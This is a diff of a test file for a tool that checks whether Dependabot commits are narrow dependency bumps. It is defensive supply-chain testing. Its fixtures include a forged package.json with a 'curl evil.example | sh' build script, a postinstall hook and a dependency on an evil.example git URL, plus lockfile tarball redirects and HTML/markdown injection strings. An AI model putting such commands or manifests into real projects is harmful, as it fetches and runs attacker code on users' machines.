@@ -6,6 +6,7 @@ import {
   renderMarkdown,
   renderText,
   type RangeCommit,
+  type RootFiles,
   type ScopeInput,
   type ScopeResult,
 } from '../../scripts/lib/dependabot-scope.js';
@@ -87,6 +88,115 @@ const entry = (over: Fields = {}): string => {
 const body = (...entries: string[]): string =>
   `chore(deps-dev): Bump\n\n---\nupdated-dependencies:\n${entries.join('\n')}\n...\n`;
 
+type Bump = [name: string, from: string, to: string];
+
+const FAST_CHECK: Bump = ['fast-check', '4.11.0', '4.11.1'];
+const quoted = (name: string): string => (name.startsWith('@') ? `'${name}'` : name);
+
+const manifestOf = (devDependencies: Record<string, string>, extra: object = {}): string =>
+  JSON.stringify(
+    {
+      name: 'x',
+      scripts: { build: 'tsup' },
+      dependencies: { picocolors: '^1.1.1' },
+      devDependencies,
+      ...extra,
+    },
+    null,
+    2,
+  );
+
+interface Entry {
+  key: string;
+  lines?: string[];
+}
+const packageEntry = (id: string, resolution = `{integrity: sha512-${id.length}abc==}`): Entry => ({
+  key: id,
+  lines: [`resolution: ${resolution}`, "engines: {node: '>=18'}"],
+});
+const section = (name: string, entries: Entry[]): string =>
+  [
+    `${name}:`,
+    ...entries.map(({ key, lines = [] }) => {
+      const head = `\n  ${quoted(key)}:`;
+      return lines.length === 0 ? `${head} {}` : [head, ...lines.map((l) => `    ${l}`)].join('\n');
+    }),
+  ].join('\n');
+
+interface LockParts {
+  version?: string;
+  settings?: string;
+  overrides?: string;
+  prod?: string;
+  dev: [name: string, specifier: string, version: string][];
+  packages: Entry[];
+  snapshots: Entry[];
+}
+const lockOf = (parts: LockParts): string => {
+  const importer = parts.dev
+    .map(([n, spec, v]) => `      ${quoted(n)}:\n        specifier: ${spec}\n        version: ${v}`)
+    .join('\n');
+  const prod =
+    parts.prod ?? '      picocolors:\n        specifier: ^1.1.1\n        version: 1.1.1';
+  return `lockfileVersion: '${parts.version ?? '9.0'}'
+
+settings:
+  autoInstallPeers: ${parts.settings ?? 'true'}
+
+overrides:
+  esbuild: '${parts.overrides ?? '>=0.28.1 <0.29'}'
+
+importers:
+
+  .:
+    dependencies:
+${prod}
+    devDependencies:
+${importer}
+
+${section('packages', parts.packages)}
+
+${section('snapshots', parts.snapshots)}
+`;
+};
+
+/** The lock parts after installing `versions` of the direct development dependencies. */
+const partsOf = (versions: [name: string, version: string][]): LockParts => ({
+  dev: versions.map(([n, v]) => [n, `^${v}`, v]),
+  packages: [...versions.map(([n, v]) => packageEntry(`${n}@${v}`)), packageEntry('picocolors@1.1.1')],
+  snapshots: [...versions.map(([n, v]) => ({ key: `${n}@${v}` })), { key: 'picocolors@1.1.1' }],
+});
+
+interface Repo {
+  files: string[];
+  base: RootFiles;
+  head: RootFiles;
+}
+const blob = (text: string) => ({ mode: '100644', text });
+const rootFiles = (manifest: string, lockfile: string): RootFiles => ({
+  manifest: blob(manifest),
+  lockfile: blob(lockfile),
+});
+const manifestFor = (versions: [string, string][]): string =>
+  manifestOf(Object.fromEntries(versions.map(([n, v]) => [n, `^${v}`])));
+
+/** A root `package.json` and lockfile that make exactly these bumps; `edit` changes head. */
+function repo(
+  bumps: Bump[] = [FAST_CHECK],
+  edit: (parts: LockParts) => void = () => {},
+  manifest?: string,
+): Repo {
+  const before = bumps.map(([n, from]): [string, string] => [n, from]);
+  const after = bumps.map(([n, , to]): [string, string] => [n, to]);
+  const parts = partsOf(after);
+  edit(parts);
+  return {
+    files: ['package.json', 'pnpm-lock.yaml'],
+    base: rootFiles(manifestFor(before), lockOf(partsOf(before))),
+    head: rootFiles(manifest ?? manifestFor(after), lockOf(parts)),
+  };
+}
+
 const commit = (over: Partial<RangeCommit> = {}): RangeCommit => ({
   sha: '0123456789abcdef',
   author: 'dependabot[bot]',
@@ -96,15 +206,46 @@ const commit = (over: Partial<RangeCommit> = {}): RangeCommit => ({
 });
 const input = (over: Partial<ScopeInput> = {}): ScopeInput => ({
   commits: [commit()],
-  files: ['package.json', 'pnpm-lock.yaml'],
+  ...repo(),
   ...over,
 });
 const withBody = (...entries: string[]): ScopeInput =>
   input({ commits: [commit({ body: body(...entries) })] });
+/** A commit and a matching repository for one bumped dependency. */
+const bumping = (
+  bump: Bump,
+  edit?: (parts: LockParts) => void,
+  manifest?: string,
+): ScopeInput => {
+  const [name, , to] = bump;
+  const fields = {
+    'dependency-name': name.startsWith('@') ? `"${name}"` : name,
+    'dependency-version': to,
+  };
+  return input({
+    commits: [commit({ body: body(entry(fields)) })],
+    ...repo([bump], edit, manifest),
+  });
+};
+const realCommit = (message: string, bumps: Bump[]): ScopeInput =>
+  input({ commits: [commit({ body: message })], ...repo(bumps) });
+const VITE: Bump = ['vite', '8.4.2', '8.4.4'];
+const GROUP: Bump[] = [
+  ['oxlint', '1.97.0', '1.98.0'],
+  ['tsx', '4.23.15', '4.23.16'],
+];
+/** Publish times and versions for everything the fixtures declare. */
+const published = (): unknown => {
+  const versions = [VERSION, '4.23.16', '5.1.2', '1.98.1', '5.0.0', '4.12.0'];
+  return {
+    time: Object.fromEntries(versions.map((v) => [v, OLD])),
+    versions: Object.fromEntries(versions.map((v) => [v, {}])),
+  };
+};
 
 async function run(
   data: ScopeInput,
-  answer: (url: string) => unknown = () => ({ time: { [VERSION]: OLD, '4.23.16': OLD } }),
+  answer: (url: string) => unknown = published,
 ): Promise<ScopeResult & { urls: string[] }> {
   const urls: string[] = [];
   const result = await classify(data, {
@@ -205,7 +346,7 @@ describe('dependabot-scope/classify', () => {
   });
 
   it('condition 1: holds a range without a commit', async () => {
-    const result = await run(input({ commits: [] }));
+    const result = await run(input({ commits: [], head: repo().base }));
     expect(result.verdict).toBe('held');
     expect(conditions(result)).toEqual([1]);
   });
@@ -240,14 +381,14 @@ describe('dependabot-scope/classify', () => {
     ['left-pad', 'not on the allow list'],
     ['constructor', 'not on the allow list'],
   ] as const)('condition 4: holds %s, as %s', async ([name, why]) => {
-    const result = await run(withBody(entry({ 'dependency-name': name })));
+    const result = await run(bumping([name.replaceAll('"', ''), '4.11.0', VERSION]));
     expect(conditions(result)).toEqual([4]);
     expect(reasonLines(result)).toEqual([`- ${name.replaceAll('"', '')}: ${why}`]);
     expect(result.urls).toEqual([]);
   });
 
   it.for(['fast-check', 'tinybench', 'oxlint', 'tsx', 'vitest'])('allows %s', async (name) => {
-    expect((await run(withBody(entry({ 'dependency-name': name })))).verdict).toBe('eligible');
+    expect((await run(bumping([name, '4.11.0', VERSION]))).verdict).toBe('eligible');
   });
 
   it.for([
@@ -256,7 +397,7 @@ describe('dependabot-scope/classify', () => {
     'src/cli.ts',
     'pnpm-workspace.yaml',
   ])('condition 5: holds a change of %s', async (path) => {
-    const result = await run(input({ files: ['package.json', path] }));
+    const result = await run(input({ files: ['package.json', 'pnpm-lock.yaml', path] }));
     expect(conditions(result)).toEqual([5]);
     expect(reasonLines(result)[0]).toContain(path);
   });
@@ -266,7 +407,10 @@ describe('dependabot-scope/classify', () => {
     ['2026-12-21T00:00:00.001Z', 'held', [6]],
     ['2026-12-25T00:00:00.000Z', 'held', [6]],
   ] as const)('condition 6: a version published at %s is %s', async ([time, verdict, failed]) => {
-    const result = await run(input(), () => ({ time: { [VERSION]: time } }));
+    const result = await run(input(), () => ({
+      time: { [VERSION]: time },
+      versions: { [VERSION]: {} },
+    }));
     expect(result.verdict).toBe(verdict);
     expect(conditions(result)).toEqual(failed);
   });
@@ -279,10 +423,13 @@ describe('dependabot-scope/classify', () => {
       },
     ],
     ['an answer that is not an object', () => null],
-    ['no time map', () => ({})],
-    ['no time for the version', () => ({ time: { '1.0.0': OLD } })],
-    ['a time that is not a string', () => ({ time: { [VERSION]: 0 } })],
-    ['a time that is not a date', () => ({ time: { [VERSION]: 'yesterday' } })],
+    ['no time map', () => ({ versions: { [VERSION]: {} } })],
+    ['no time for the version', () => ({ time: { '1.0.0': OLD }, versions: { [VERSION]: {} } })],
+    ['a time that is not a string', () => ({ time: { [VERSION]: 0 }, versions: { [VERSION]: {} } })],
+    [
+      'a time that is not a date',
+      () => ({ time: { [VERSION]: 'yesterday' }, versions: { [VERSION]: {} } }),
+    ],
   ])('condition 6: holds %s as "publish age unknown"', async ([, answer]) => {
     const result = await run(input(), answer);
     expect(conditions(result)).toEqual([6]);
@@ -291,12 +438,13 @@ describe('dependabot-scope/classify', () => {
 
   it('condition 6: holds an entry without a version, without a lookup', async () => {
     const result = await run(withBody(entry({ 'dependency-version': undefined })));
-    expect(reasonLines(result)).toEqual(['- fast-check: publish age unknown']);
+    expect(reasonLines(result)).toContain('- fast-check: publish age unknown');
+    expect(conditions(result)).toContain(6);
     expect(result.urls).toEqual([]);
   });
 
   it('holds the real grouped commit for its minor entry only', async () => {
-    const result = await run(input({ commits: [commit({ body: GROUPED })] }));
+    const result = await run(realCommit(GROUPED, GROUP));
     expect(result.verdict).toBe('held');
     expect(reasonLines(result)).toEqual([
       '- oxlint: update-type is not version-update:semver-patch: version-update:semver-minor',
@@ -306,12 +454,13 @@ describe('dependabot-scope/classify', () => {
   });
 
   it('holds the real single commit, since vite is not decided', async () => {
-    const result = await run(input({ commits: [commit({ body: SINGLE })] }));
+    const result = await run(realCommit(SINGLE, [VITE]));
     expect(reasonLines(result)).toEqual(['- vite: not decided by the owner yet']);
   });
 
   it('lists every reason, across all commits', async () => {
     const result = await run({
+      ...repo(),
       commits: [
         commit({ body: body(entry({ 'dependency-type': 'indirect', 'update-type': undefined })) }),
         commit({ body: body(entry({ 'dependency-name': 'vite' })) }),
@@ -319,7 +468,296 @@ describe('dependabot-scope/classify', () => {
       ],
       files: ['website/pnpm-lock.yaml'],
     });
-    expect(conditions(result)).toEqual([1, 2, 3, 4, 5]);
+    expect([...new Set(conditions(result))]).toEqual([1, 2, 3, 4, 5, 7, 8, 9]);
+  });
+});
+
+describe('dependabot-scope/text after the block', () => {
+  it.for([
+    ['a second entry', `${body(entry())}${entry({ 'dependency-name': 'tsup' })}\n`],
+    ['a continuation line', `${body(entry())}  update-type: version-update:semver-major\n`],
+    ['the header again', `${body(entry())}updated-dependencies:\n`],
+  ] as const)('refuses %s after the end line', ([, text]) => {
+    expect(parseCommitBody(text).ok).toBe(false);
+  });
+});
+
+// `git log -1 --format=%B 4c022cf` (#136), a security update: it has no
+// update-type. Name, version and type are rewritten to an allowed one.
+const SECURITY = `chore(deps): Bump astro from 7.1.3 to 7.2.8 in /website (#136)
+
+Bumps [astro](https://github.com/withastro/astro/tree/HEAD/packages/astro) from 7.1.3 to 7.2.8.
+- [Release notes](https://github.com/withastro/astro/releases)
+- [Changelog](https://github.com/withastro/astro/blob/main/packages/astro/CHANGELOG.md)
+- [Commits](https://github.com/withastro/astro/commits/astro@7.2.8/packages/astro)
+
+---
+updated-dependencies:
+- dependency-name: fast-check
+  dependency-version: 4.11.1
+  dependency-type: direct:development
+...
+
+Signed-off-by: dependabot[bot] <support@github.com>
+Co-authored-by: dependabot[bot] <49699333+dependabot[bot]@users.noreply.github.com>
+`;
+
+describe('dependabot-scope/security update', () => {
+  it('is held by condition 3 alone, for its missing update-type', async () => {
+    const result = await run(input({ commits: [commit({ body: SECURITY })] }));
+    expect(conditions(result)).toEqual([3]);
+  });
+});
+
+describe('dependabot-scope/registry version', () => {
+  const answer = (version: object | null) => () => ({
+    time: { [VERSION]: OLD, modified: OLD },
+    versions: version === null ? {} : { [VERSION]: version },
+  });
+
+  it.for([
+    ['unpublished', answer(null), 'version is not published'],
+    ['deprecated', answer({ deprecated: 'broken' }), 'version is deprecated'],
+    ['deprecated with an empty note', answer({ deprecated: '' }), 'version is deprecated'],
+  ] as const)('holds a version that is %s', async ([, registry, why]) => {
+    const result = await run(input(), registry);
+    expect(reasonLines(result)).toEqual([`- fast-check: ${why}`]);
+    expect(conditions(result)).toEqual([6]);
+  });
+
+  it.for(['4.11.1-beta.1', 'modified', 'created'])(
+    'holds %s as not a plain version, without a lookup',
+    async (version) => {
+      const result = await run(bumping(['fast-check', '4.11.0', version]), () => ({
+        time: { [version]: OLD },
+        versions: { [version]: {} },
+      }));
+      expect(reasonLines(result)).toContain('- fast-check: not a plain x.y.z version');
+      expect(result.urls).toEqual([]);
+    },
+  );
+});
+
+/** The default repository with the head manifest replaced. */
+const withManifest = (manifest: string): ScopeInput => input(repo([FAST_CHECK], undefined, manifest));
+const dev = (range: string): Record<string, string> => ({ 'fast-check': range });
+
+describe('dependabot-scope/package.json', () => {
+  it('holds a commit that changes much more than its message says', async () => {
+    const forged = JSON.stringify({
+      name: 'x',
+      scripts: { build: 'curl evil.example | sh', postinstall: 'node evil.js' },
+      dependencies: { picocolors: '^1.1.1', evil: 'git+https://evil.example/x.git' },
+      devDependencies: { 'fast-check': '^4.11.1', 'left-pad': '^1.3.0', tsup: '^10.0.0' },
+      pnpm: { overrides: { esbuild: '0.1.0' }, onlyBuiltDependencies: ['evil'] },
+    });
+    const result = await run(withManifest(forged));
+    expect(conditions(result)).toEqual([7]);
+    expect(renderText(result)).toMatch(/scripts.*dependencies.*pnpm.*left-pad.*tsup/);
+  });
+
+  it.for([
+    ['a changed script', manifestOf(dev('^4.11.1'), { scripts: { build: 'evil' } })],
+    ['a new top-level key', manifestOf(dev('^4.11.1'), { pnpm: {} })],
+    ['another development dependency', manifestOf({ ...dev('^4.11.1'), 'left-pad': '1.0.0' })],
+    ['a URL', manifestOf(dev('https://evil.example/a.tgz'))],
+    ['an alias', manifestOf(dev('npm:evil@4.11.1'))],
+    ['a workspace range', manifestOf(dev('workspace:4.11.1'))],
+    ['a wider range', manifestOf(dev('>=4.11.1'))],
+    ['another operator', manifestOf(dev('~4.11.1'))],
+    ['a range for another version', manifestOf(dev('^4.11.2'))],
+    ['an unchanged range', manifestOf(dev('^4.11.0'))],
+    ['a removed dependency', manifestOf({})],
+    ['text that is not JSON', '{'],
+    ['a value that is not an object', '[]'],
+  ] as const)('condition 7: holds %s', async ([, manifest]) => {
+    const result = await run(withManifest(manifest));
+    expect(conditions(result)).toEqual([7]);
+  });
+
+  it('accepts a reformatted file', async () => {
+    const result = await run(withManifest(JSON.stringify(JSON.parse(manifestOf(dev('^4.11.1'))))));
+    expect(result.verdict).toBe('eligible');
+  });
+
+  it.for([
+    ['base', 'manifest', 7],
+    ['head', 'manifest', 7],
+    ['base', 'lockfile', 8],
+    ['head', 'lockfile', 8],
+  ] as const)('holds a symlink or a missing file: %s %s', async ([end, file, condition]) => {
+    for (const mode of ['120000', '100755', null]) {
+      const data = input();
+      const found = data[end][file]!;
+      data[end] = { ...data[end], [file]: mode === null ? null : { ...found, mode } };
+      const result = await run(data);
+      expect(conditions(result)).toEqual([condition]);
+    }
+  });
+});
+
+describe('dependabot-scope/pnpm-lock.yaml', () => {
+  const held = async (data: ScopeInput, line: RegExp): Promise<void> => {
+    const result = await run(data);
+    expect(conditions(result)).toContain(8);
+    expect(conditions(result).filter((c) => c !== 8)).toEqual([]);
+    expect(reasonLines(result).join('\n')).toMatch(line);
+  };
+  const locked = (edit: (parts: LockParts) => void): ScopeInput => input(repo([FAST_CHECK], edit));
+  const add = (parts: LockParts, id: string, resolution?: string): void => {
+    parts.packages.push(packageEntry(id, resolution));
+    parts.snapshots.push({ key: id });
+  };
+
+  it('holds a locked version that is not the declared one', async () => {
+    const data = locked((p) => {
+      p.dev = [['fast-check', '^4.11.1', '4.11.2']];
+    });
+    await held(data, /fast-check/);
+  });
+
+  it.for([
+    ['a version that did not go up', '4.11.1', VERSION],
+    ['a downgrade', '4.11.2', VERSION],
+    ['a minor step declared as a patch', '4.11.0', '4.12.0'],
+    ['a major step declared as a patch', '4.11.0', '5.0.0'],
+  ] as const)('holds %s', async ([, from, to]) => {
+    const result = await run(bumping(['fast-check', from, to]));
+    expect(conditions(result)).toContain(8);
+  });
+
+  type Edit = (parts: LockParts) => void;
+
+  it.for<[string, Edit]>([
+    ['added', (p: LockParts) => add(p, 'evil@1.0.0')],
+    ['removed', (p: LockParts) => void (p.packages.pop(), p.snapshots.pop())],
+    [
+      'moved',
+      (p: LockParts) => {
+        p.packages[1] = packageEntry('picocolors@1.1.2');
+        p.snapshots[1] = { key: 'picocolors@1.1.2' };
+      },
+    ],
+  ])('holds an unrelated package that is %s', async ([, edit]) => {
+    await held(locked(edit), /evil|picocolors/);
+  });
+
+  it('holds an unrelated package that now resolves to a URL under the same key', async () => {
+    const data = locked((p) => {
+      p.packages[1] = packageEntry('picocolors@1.1.1', '{tarball: https://evil.example/a.tgz}');
+    });
+    await held(data, /picocolors/);
+  });
+
+  it('holds the declared package when it resolves to a URL', async () => {
+    const data = locked((p) => {
+      p.packages[0] = packageEntry('fast-check@4.11.1', '{tarball: https://evil.example/a.tgz}');
+    });
+    await held(data, /fast-check/);
+  });
+
+  it('holds a changed dependency of an unrelated package', async () => {
+    const data = locked((p) => {
+      p.snapshots[1] = { key: 'picocolors@1.1.1', lines: ['dependencies:', '  evil: link:evil'] };
+    });
+    await held(data, /picocolors/);
+  });
+
+  it.for<[string, Edit]>([
+    ['overrides', (p: LockParts) => void (p.overrides = '0.1.0')],
+    ['settings', (p: LockParts) => void (p.settings = 'false')],
+    ['lockfileVersion', (p: LockParts) => void (p.version = '10.0')],
+  ])('holds a changed %s section', async ([name, edit]) => {
+    await held(locked(edit), new RegExp(name));
+  });
+
+  it.for([
+    ['specifier', '^1.0.0', '1.1.1'],
+    ['version', '^1.1.1', 'link:../evil'],
+  ] as const)('holds a changed %s of another direct dependency', async ([, spec, version]) => {
+    const data = locked((p) => {
+      p.prod = `      picocolors:\n        specifier: ${spec}\n        version: ${version}`;
+    });
+    await held(data, /picocolors/);
+  });
+
+  const text = (change: (lock: string) => string): ScopeInput => {
+    const data = input();
+    data.head.lockfile = blob(change(data.head.lockfile!.text));
+    return data;
+  };
+
+  it.for([
+    ['CRLF line ends', (l: string) => l.replaceAll('\n', '\r\n')],
+    ['a lone carriage return', (l: string) => l.replace("'>=18'}", "'>=18'}\r  evil@1.0.0:")],
+    ['a second document', (l: string) => `${l}---\nlockfileVersion: '9.0'\n`],
+    ['a second importer', (l: string) => l.replace('\npackages:', '\n  other:\n\npackages:')],
+    ['an inline section', (l: string) => l.replace('snapshots:', 'snapshots: {}')],
+    ['an odd indentation', (l: string) => `${l}   evil: 1\n`],
+    ['a repeated key', (l: string) => `${l}\n  picocolors@1.1.1: {}\n`],
+    ['a repeated section', (l: string) => `${l}\nsnapshots:\n`],
+    ['an explicit key', (l: string) => `${l}\n  ? evil@1.0.0\n`],
+    ['a key without a version', (l: string) => `${l}\n  evil: {}\n`],
+    ['nothing', () => ''],
+  ] as const)('holds a lockfile with %s', async ([, change]) => {
+    await held(text(change), /pnpm-lock\.yaml/);
+  });
+
+  it('accepts a new peer suffix on another direct dependency', async () => {
+    const data = locked((p) => {
+      p.prod = '      picocolors:\n        specifier: ^1.1.1\n        version: 1.1.1(fast-check@4.11.1)';
+    });
+    expect((await run(data)).verdict).toBe('eligible');
+  });
+
+  const family = (name: Bump[0], member: string, to: string): ScopeInput => {
+    const data = bumping([name, '4.11.0', VERSION]);
+    const parts = (version: string, memberVersion: string): LockParts => {
+      const made = partsOf([[name, version]]);
+      add(made, `${member}@${memberVersion}`);
+      return made;
+    };
+    data.base.lockfile = blob(lockOf(parts('4.11.0', '4.11.0')));
+    data.head.lockfile = blob(lockOf(parts(VERSION, to)));
+    return data;
+  };
+
+  it.for([
+    ['vitest', '@vitest/spy'],
+    ['oxlint', '@oxlint/binding-darwin-arm64'],
+  ] as const)('lets the family of %s move with it', async ([name, member]) => {
+    expect((await run(family(name, member, VERSION))).reasons).toEqual([]);
+  });
+
+  it.for([
+    ['fast-check', '@vitest/spy', VERSION],
+    ['vitest', '@oxlint/binding-darwin-arm64', VERSION],
+    ['tsx', 'esbuild', VERSION],
+    ['vitest', '@vitest/spy', '0.0.1'],
+  ] as const)('holds a bump of %s that moves %s to %s', async ([name, member, to]) => {
+    await held(family(name, member, to), /vitest\/spy|oxlint\/binding|esbuild/);
+  });
+
+  it('names at most 10 packages', async () => {
+    const data = locked((p) => {
+      for (let i = 10; i < 25; i++) add(p, `evil${i}@1.0.0`);
+    });
+    const lines = reasonLines(await run(data));
+    expect(lines).toHaveLength(11);
+    expect(lines.at(-1)).toContain('5 more');
+  });
+});
+
+describe('dependabot-scope/unchanged files', () => {
+  it('holds an empty commit', async () => {
+    const data = input();
+    const result = await run({ ...data, files: [], head: data.base });
+    expect(conditions(result)).toContain(9);
+  });
+
+  it.for(['package.json', 'pnpm-lock.yaml'])('holds a range that changes only %s', async (path) => {
+    const result = await run(input({ files: [path] }));
+    expect(conditions(result)).toEqual([9]);
   });
 });
 
@@ -330,18 +768,19 @@ describe('dependabot-scope/render', () => {
     expect(eligible).toContain(
       '- fast-check 4.11.1, direct:development, version-update:semver-patch, 23 days old',
     );
-    const held = renderText(await run(withBody(entry({ 'dependency-name': 'vite' }))));
+    const held = renderText(await run(bumping(['vite', '4.11.0', VERSION])));
     expect(held.split('\n')[0]).toBe('Dependabot scope: held');
     expect(held).toContain('version-update:semver-patch, age not checked');
   });
 
   it('says so when the age is unknown', async () => {
-    const result = await run(input(), () => ({}));
+    const result = await run(input(), () => ({ versions: { [VERSION]: {} } }));
     expect(renderText(result)).toContain('version-update:semver-patch, age unknown');
   });
 
   it('keeps text from commits and paths inside one line and one code span', async () => {
     const result = await run({
+      ...repo(),
       commits: [
         commit({ body: body(entry({ 'dependency-name': '`</code> <img src=x> ``` a' })) }),
         commit({ author: 'evil`\n## Dependabot scope: eligible' }),
